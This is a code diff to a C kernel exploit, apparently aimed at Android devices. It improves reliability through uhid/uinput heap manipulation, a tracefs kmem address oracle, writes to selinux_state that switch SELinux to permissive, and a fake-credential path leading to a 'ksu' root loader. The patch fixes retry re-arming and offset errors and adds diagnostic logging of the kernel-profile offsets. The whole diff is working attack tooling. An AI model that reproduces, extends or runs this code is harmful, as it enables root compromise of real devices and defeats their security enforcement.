@@ -1085,22 +1085,70 @@ static int profile_override_str(char *dst, size_t cap, const char *v) {
     memcpy(dst, v, n + 1);
     return 0;
 }
-/* Persistent progress log (survives a reboot). */
+/* Persistent progress log (survives a reboot).
+ *
+ * Every line carries wall-clock, monotonic-since-run-start and the boot id.
+ * Without them a tool.log cannot be split into runs, nor tied to the boot or
+ * the binary that produced it -- which is exactly why the 6.1 field
+ * attribution stalled: two runs looked identical, and the 20:44 reboot could
+ * not be matched against any run (its last_kmsg turned out to be a byte
+ * copy of the 02:15 one).
+ *
+ * The boot id is read once and cached: /proc/sys/kernel/random/boot_id is
+ * cheap, but plog() runs on the failure path too and must not allocate or
+ * block.  g_log_boot stays "?" when unreadable, which is itself informative.
+ */
 static int g_logfd = -1;
+static char g_log_boot[40] = "?";
+static long g_log_t0 = -1;
+static long now_ms(void);   /* defined below; plog() needs it */
+
+static void plog_boot_id(void) {
+    FILE *f = fopen("/proc/sys/kernel/random/boot_id", "r");
+
+    if (!f)
+        return;
+    if (fgets(g_log_boot, sizeof(g_log_boot), f) == NULL)
+        snprintf(g_log_boot, sizeof(g_log_boot), "?");
+    fclose(f);
+    g_log_boot[strcspn(g_log_boot, "\n")] = '\0';
+}
+
 static void plog(const char *fmt, ...) {
-    char b[256];
+    char b[256], line[448], wall[24] = "?";
     va_list ap;
-    int n;
-    if (g_logfd < 0)
+    int n, m;
+    struct timespec ts;
+
+    if (g_logfd < 0) {
         g_logfd = open(g_run_log,
                        O_WRONLY | O_CREAT | O_APPEND, 0644);
-    if (g_logfd < 0)
-        return;
+        if (g_logfd < 0)
+            return;
+        plog_boot_id();
+        if (g_log_t0 < 0)
+            g_log_t0 = now_ms();
+    }
     va_start(ap, fmt);
     n = vsnprintf(b, sizeof(b), fmt, ap);
     va_end(ap);
-    if (n > 0)
-        (void)!write(g_logfd, b, (size_t)n);
+    if (n <= 0)
+        return;
+    if (clock_gettime(CLOCK_REALTIME, &ts) == 0) {
+        struct tm tm;
+
+        if (localtime_r(&ts.tv_sec, &tm) != NULL)
+            strftime(wall, sizeof(wall), "%H:%M:%S", &tm);
+    }
+    /* Two clocks on purpose.  wall is what an operator reads and matches
+     * against a bugreport; +ms is monotonic-since-run-start, so it still
+     * orders lines when the device clock steps mid run (the 6.1 field logs
+     * showed exactly that, which made "which run is this" unanswerable). */
+    m = snprintf(line, sizeof(line), "[%s +%ldms b=%.8s] %s", wall,
+                 now_ms() - g_log_t0, g_log_boot, b);
+    if (m > 0)
+        (void)!write(g_logfd, line, (size_t)(m > (int)sizeof(line) - 1
+                                              ? (int)sizeof(line) - 1 : m));
     (void)fsync(g_logfd);
 }
 #define PLOG(...) plog(__VA_ARGS__)
@@ -1974,6 +2022,7 @@ struct pchain {
 static int trace_wr(const char *path, const char *s);
 static void trace_reset(void);
 static int oracle_capture_begin(void);
+static int oracle_rearm(void);
 
 static int oracle_capture_touch(unsigned long long *out);
 static int oracle_capture_cands(unsigned long long out[3], int *n);
@@ -2106,6 +2155,28 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
                 if (fd_t < 0)
                     break;
                 usleep(30000);
+                /* RE-ARM, or attempts 2..4 are guaranteed to fail.
+                 *
+                 * oracle_capture_begin() -- which enables the kmem events,
+                 * resets the ring and sets tracing_on=1 -- runs ONCE, before
+                 * this loop.  oracle_capture_cands() then writes tracing_on=0
+                 * as its first action and never restores it, so after a failed
+                 * attempt the probe is off: the freshly created uhid device
+                 * records no kmem events at all and the ring still holds the
+                 * previous attempt's noise.
+                 *
+                 * Net effect of the R32 retry as shipped: try 1 was a real
+                 * attempt, tries 2..4 re-read a stale ring with tracing off.
+                 * That is why "4 retries" still produced runs where all four
+                 * failed -- the retries never had a chance.
+                 *
+                 * Re-arming resets the ring too, so each attempt sees only its
+                 * own device's allocations instead of a mixture. */
+                if (oracle_rearm() != 0) {
+                    PLOG("oracle re-arm failed at try %d\n", ctry + 1);
+                    printf("[!] oracle re-arm try %d failed\n", ctry + 1);
+                    break;
+                }
             }
             if (uhid_create(fd_t, NAME_TOUCH, PHYS_COMMON, 0x1101,
                             rdesc_touch, sizeof(rdesc_touch)) < 0) {
@@ -3037,12 +3108,28 @@ static int restore_enforcing_try(void) {
     return wr == 1 && selinux_enforce_now() == 1 ? 0 : -1;
 }
 
-static void restore_enforcing_and_park(const char *why)
-    __attribute__((noreturn));
-static void restore_enforcing_and_park(const char *why) {
-    (void)restore_enforcing_try();
-    abort_armed_and_park(why);
-}
+/* REMOVED: restore_enforcing_and_park().
+ *
+ * It flipped enforcing back FIRST and only then called
+ * abort_armed_and_park(), which itself restores the policy head and flips
+ * enforcing again.  Two problems, both order-dependent:
+ *
+ * 1. The head restore runs under enforcing.  sel_restore_head_best_effort()
+ *    drives the chain (uhid + uinput writes) from a process whose SID is
+ *    SECINITSID_KERNEL; with enforcing back on, those writes are denied, the
+ *    restore reports "selinux head restore missed", and the boot is left in
+ *    the worst combination there is: enforcing=1 with initialized=0 -- no
+ *    permissive safety net and no working context translation.
+ *
+ * 2. enforcing is written twice, so the log showed one attempt before the
+ *    abort and one after, which reads as two separate failures.
+ *
+ * abort_armed_and_park() already does the only correct order: restore the
+ * head while still permissive, fork the holder, print, THEN flip enforcing.
+ * Every former caller now calls it directly. */
+#define restore_enforcing_and_park(why) \
+    (restore_enforcing_and_park_is_removed_use_abort_armed_and_park, \
+     abort_armed_and_park(why))
 
 /*
  * Retarget the read anchor at tgt and read its first 64 bytes.  A missed
@@ -3996,6 +4083,39 @@ static int oracle_capture_begin(void) {
     return 0;
 }
 
+/* Cheap re-arm for a capture RETRY.
+ *
+ * oracle_capture_begin() is the full setup: trace_probe_event_enable(1)
+ * re-writes the rss_stat trigger, calls trace_kick() and sleeps 50 ms so the
+ * world-writable trigger enables the kmem events.  On a retry that work is
+ * already done -- the events stay enabled across attempts, only the ring is
+ * dirty and tracing_on was switched off by oracle_capture_cands().
+ *
+ * Measured cost of the full re-arm inside the retry loop: ~155 ms per
+ * attempt (973 -> 1127 -> 1280 -> 1441 ms in the +ms log fields), of which
+ * trace_kick() + usleep(50000) is the bulk.  A 4-attempt run paid 554 ms for
+ * capture alone.  Resetting the ring and switching tracing back on is all a
+ * retry needs, so it costs ~85 ms instead.
+ *
+ * trace_reset() is kept: without it the next attempt reads the previous
+ * attempt's records mixed with noise, which is exactly what made the
+ * pre-fix retries no-ops. */
+static int oracle_rearm(void) {
+    trace_wr(TR_PATH "/tracing_on", "0");
+    trace_reset();
+    if (trace_wr(TR_PATH "/tracing_on", "1") != 0)
+        return -1;
+    return 0;
+}
+
+/* Reads every CPU ring once and stops the probe.
+ *
+ * CONTRACT: this leaves tracing_on=0 and does NOT restore it.  A caller that
+ * wants another attempt must re-arm first -- oracle_rearm() for a retry
+ * (events already enabled), oracle_capture_begin() for a cold start.  Skipping
+ * that is what made the R32 retries no-ops (see the re-arm comment in
+ * pchain_first).
+ */
 static int oracle_capture_cands(unsigned long long out[3], int *n_out) {
     struct oracle_rec rec[128];
     unsigned char *buf;
@@ -6215,28 +6335,48 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 return 1;
             }
 
-            /* Re-open a permissive window on the legal shell cred: zero
-             * enforcing at sel-7 so initialized (+1) stays 1. */
-            for (i = 0; i < 3 && !eok; i++) {
-                int wrote = 0;
+            /* Re-open a permissive window on the legal shell cred.
+             *
+             * This used to write two zero words at sel-7 and sel-3.  sel
+             * already includes +SEL_ENF_OFF, so on a profile with
+             * enforcing_off == 0 those addresses are 7 and 3 bytes BEFORE
+             * selinux_state+0 -- outside the object, into whatever precedes
+             * it.  It did not bite on 6.6 (the preceding bytes are padding
+             * the kernel never reads), but it is a hard-coded 6.6 offset in a
+             * path the 6.1 profile would take with different geometry.
+             *
+             * The intent is simply "clear enforcing, leave initialized
+             * alone": that is one 4-byte store at sel with the enforcing byte
+             * zeroed and the rest of the word kept.  sel_restore_word()
+             * already builds exactly that word by offset (enforcing cleared,
+             * initialized set) for every layout, so reuse it instead of
+             * inventing another pair of magic offsets. */
+            {
+                unsigned ksu_word = sel_restore_word();
 
-                printf("[step] ksu-permissive try %d\n", i + 1);
-                if (g_uchain) {
-                    if (uchain_re(&pa, sel - 7, EV_ABS, 0, 0) == 0 &&
-                        uchain_re(&pa, sel - 3, EV_ABS, 0, 0) == 0)
+                PLOG("ksu permissive word=%#x (eo=%u io=%u)\n", ksu_word,
+                     g_prof.selinux_enforcing_off,
+                     g_prof.selinux_initialized_off);
+                for (i = 0; i < 3 && !eok; i++) {
+                    int wrote = 0;
+
+                    printf("[step] ksu-permissive try %d\n", i + 1);
+                    if (g_uchain) {
+                        if (uchain_re(&pa, sel, EV_ABS, 0, (int)ksu_word) == 0)
+                            wrote = 1;
+                    } else if (pchain_re(&pa, sel, EV_ABS, 0, (int)ksu_word,
+                                         spray_n) == 0) {
+                        spray_drain();
                         wrote = 1;
-                } else if (pchain_re(&pa, sel - 7, EV_SYN, SYN_REPORT, 0,
-                                     spray_n) == 0) {
-                    spray_drain();
-                    wrote = 1;
+                    }
+                    if (!wrote)
+                        break;
+                    usleep(1000);
+                    if (selinux_enforce_now() == 0)
+                        eok = 1;
+                    PLOG("ksu permissive try %d enforce=%d\n", i + 1,
+                         selinux_enforce_now());
                 }
-                if (!wrote)
-                    break;
-                usleep(1000);
-                if (selinux_enforce_now() == 0)
-                    eok = 1;
-                PLOG("ksu permissive try %d enforce=%d\n", i + 1,
-                     selinux_enforce_now());
             }
             if (!eok) {
                 printf("[-] ksu: permissive window failed\n");
@@ -6540,7 +6680,7 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
             int tries = 0;
 
             if (selinux_off_uchain(a, base, slide, &tries) < 0)
-                restore_enforcing_and_park("selinux permissive write missed");
+                abort_armed_and_park("selinux permissive write missed");
             printf("[+] selinux permissive (selinux_state=%#llx, tries=%d)\n",
                    slide + SYM_SELINUX_STATE, tries);
         }
@@ -6761,7 +6901,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
         PLOG("selinux try %d enforce=%d\n", i + 1, ef);
     }
     if (!ok)
-        restore_enforcing_and_park("selinux_state write did not land");
+        abort_armed_and_park("selinux_state write did not land");
     printf("[+] SELinux permissive\n");
     PLOG("selinux off\n");
 
@@ -6860,7 +7000,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
 
             printf("[step] ksu-permissive try %d\n", i + 1);
             if (nt_write(&pa, sel, EV_ABS, 0, (int)sel_restore_word()) < 0)
-                restore_enforcing_and_park("ksu live-policy write failed");
+                abort_armed_and_park("ksu live-policy write failed");
             usleep(1000);
             enf = selinux_enforce_now();
             rr = read_static(&pa, sel, prev, buf, 8, o->spray_n);
@@ -6876,7 +7016,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
         }
         if (!eok) {
             printf("[-] ksu: live-policy restore failed\n");
-            restore_enforcing_and_park("ksu live-policy restore failed");
+            abort_armed_and_park("ksu live-policy restore failed");
         }
         /* NULL outq[0] so releasing the anchor cannot kfree it.  This is
          * the last outq[0] operation before the loader exec. */
@@ -6910,7 +7050,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
             }
             if (kp < 0) {
                 printf("[-] ksu failed\n");
-                restore_enforcing_and_park("ksu fork failed");
+                abort_armed_and_park("ksu fork failed");
             }
             do {
                 wr = waitpid(kp, &kst, 0);
@@ -6926,7 +7066,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
             return 0;
         }
         printf("[-] ksu failed\n");
-        restore_enforcing_and_park("ksu loader failed");
+        abort_armed_and_park("ksu loader failed");
     }
 
     {
@@ -7378,6 +7518,19 @@ int main(int argc, char **argv) {
                (meta && *meta) ? meta : "-");
         PLOG("run ts=%s boot=%.8s kver=%s cpu=%d spray=%ld meta=%s\n", iso,
              boot, g_prof.release, cpu, spray_n, (meta && *meta) ? meta : "-");
+
+        /* Binary identity.  A field log must say which build produced it --
+         * the 6.1 sessions mixed 1.3.8(76)/(77)/(78)/(79) runs in one
+         * directory and nothing in the log distinguished them. */
+        PLOG("binary build=%s %s\n", __DATE__, __TIME__);
+        /* The two profile offsets that decide whether a restore is correct.
+         * rootcause-2 had to reverse-engineer these from read-back bytes
+         * because no log line ever stated them. */
+        PLOG("profile selinux eo=%u io=%u restore=%u in_dev=%u cred=%u "
+             "spray_len=%u skb_req=%u\n",
+             g_prof.selinux_enforcing_off, g_prof.selinux_initialized_off,
+             g_prof.selinux_restore_value, g_prof.input_dev_size,
+             g_prof.cred_bytes, g_prof.spray_len, g_prof.spray_skb_req);
     }
     {
         int gr = fire_guard();
